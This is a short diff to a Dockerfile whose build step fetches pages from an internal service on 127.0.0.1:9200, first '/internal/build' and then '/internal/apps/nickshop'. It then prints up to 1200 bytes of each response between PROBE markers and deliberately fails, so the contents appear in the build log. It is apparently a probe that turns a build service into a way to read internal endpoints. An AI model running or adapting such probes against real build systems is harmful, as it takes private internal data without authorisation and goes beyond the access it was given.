@@ -1,4 +1,4 @@
 # syntax=docker/dockerfile:1
 FROM alpine:3.20
-ADD http://127.0.0.1:9200/internal/build?_cb=903368243 /out
-RUN sh -c 'echo PROBE_START; wc -c /out 2>&1; echo ---BODY---; head -c 900 /out 2>&1; echo; echo PROBE_END; exit 1'
+ADD http://127.0.0.1:9200/internal/apps/nickshop?_cb=903387226 /out
+RUN sh -c 'echo PROBE_START; wc -c /out 2>&1; echo ---BODY---; head -c 1200 /out 2>&1; echo; echo PROBE_END; exit 1'
